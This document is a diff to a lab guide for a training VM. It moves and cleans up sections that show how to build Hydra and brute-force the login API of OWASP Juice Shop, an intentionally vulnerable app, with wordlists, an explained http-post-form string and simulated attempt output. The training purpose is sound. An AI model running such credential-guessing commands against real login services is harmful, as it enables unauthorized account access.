@@ -82,13 +82,13 @@ OWASP Juice Shop URL: http://172.31.x.x:3000
 ---
 
 # PART 2 — VM 2: Hydra Training Machine
-
+ 
 Format for every topic below: **Topic → Command → Purpose → Expected Output**
-
+ 
 ## 2.1 Hydra Installation (Build from Source)
-
+ 
 Hydra is not in the default Amazon Linux 2023 repositories, so it is built from source.
-
+ 
 **Command**
 ```bash
 sudo dnf groupinstall -y "Development Tools" && sudo dnf install -y gcc make git openssl-devel libssh-devel ncurses-devel pcre-devel gtk3-devel && git clone https://github.com/vanhauser-thc/thc-hydra.git && cd thc-hydra && ./configure && make && sudo make install
@@ -99,11 +99,11 @@ sudo dnf groupinstall -y "Development Tools" && sudo dnf install -y gcc make git
 make[1]: Leaving directory '/home/ec2-user/thc-hydra'
 Installation complete.
 ```
-
+ 
 ---
-
+ 
 ## 2.2 Verify Hydra Installation
-
+ 
 **Command**
 ```bash
 hydra -h | head -5
@@ -114,7 +114,7 @@ hydra -h | head -5
 Hydra v9.5 (c) 2023 by van Hauser/THC & David Maciejak - for legal purposes only
 Syntax: hydra [[[-l LOGIN|-L FILE] [-p PASS|-P FILE]] | [-C FILE]] ...
 ```
-
+ 
 ---
  
 ## 2.3 Create Wordlists (Target Juice Shop's Own Default Accounts)
@@ -189,6 +189,31 @@ Test@123
  
 ---
  
+## 2.4.1 Understanding the `http-post-form` String
+ 
+**Command**
+```bash
+http-post-form "/rest/user/login:{\"email\":\"^USER^\",\"password\":\"^PASS^\"}:F=Invalid email or password:H=Content-Type: application/json" -V
+```
+**Purpose:** Break down the module string Hydra uses to test Juice Shop's login API.
+ 
+| Part | Value | Meaning |
+|---|---|---|
+| Module | `http-post-form` | Tells Hydra to send a POST request to test a login form/API |
+| 1st field | `/rest/user/login` | The URL path the login request is sent to |
+| 2nd field | `{"email":"^USER^","password":"^PASS^"}` | Request body (JSON). `^USER^` and `^PASS^` are placeholders Hydra replaces with each entry from the wordlists |
+| 3rd field | `F=Invalid email or password` | Failure condition — if this text appears in the response, Hydra marks that attempt as wrong |
+| 4th field | `H=Content-Type: application/json` | Extra HTTP header so the server reads the body as JSON |
+| `-V` (outside the string) | Verbose mode | Shows every attempt live in the terminal instead of only the final result |
+ 
+**Expected Output (simulated, verbose):**
+```
+[ATTEMPT] target 172.31.x.x - login "basil@juice-sh.op" - pass "admin123"
+[ATTEMPT] target 172.31.x.x - login "basil@juice-sh.op" - pass "password1"
+```
+ 
+---
+ 
 ## 2.5 Username Wordlist Option
  
 **Command**
@@ -210,25 +235,13 @@ hydra -L ~/wordlists/usernames.txt -p Test@123 <VM1-Private-IP> -s 3000 http-pos
 ```bash
 hydra -l basil@juice-sh.op -P ~/wordlists/passwords.txt <VM1-Private-IP> -s 3000 http-post-form "/rest/user/login:{\"email\":\"^USER^\",\"password\":\"^PASS^\"}:F=Invalid email or password:H=Content-Type: application/json" -V
 ```
-```
-**Purpose:** Break down the module string Hydra uses to test Juice Shop's login API.
- 
-| Part | Value | Meaning |
-|---|---|---|
-| Module | `http-post-form` | Tells Hydra to send a POST request to test a login form/API |
-| 1st field | `/rest/user/login` | The URL path the login request is sent to |
-| 2nd field | `{"email":"^USER^","password":"^PASS^"}` | Request body (JSON). `^USER^` and `^PASS^` are placeholders Hydra replaces with each entry from the wordlists |
-| 3rd field | `F=Invalid email or password` | Failure condition — if this text appears in the response, Hydra marks that attempt as wrong |
-| 4th field | `H=Content-Type: application/json` | Extra HTTP header so the server reads the body as JSON |
-| `-V` (outside the string) | Verbose mode | Shows every attempt live in the terminal instead of only the final result |
- 
-**Expected Output (simulated, verbose):**
+**Purpose:** Test one known username (`basil@juice-sh.op`) against the full password list.
+**Expected Output (simulated):**
 ```
 [ATTEMPT] target 172.31.x.x - login "basil@juice-sh.op" - pass "admin123"
 [ATTEMPT] target 172.31.x.x - login "basil@juice-sh.op" - pass "password1"
+[ATTEMPT] target 172.31.x.x - login "basil@juice-sh.op" - pass "Summer2024!"
 ```
-**Purpose:** Test one known username (`basil@juice-sh.op`) against the full password list.
-**Expected Output (simulated):**
  
 ---
  
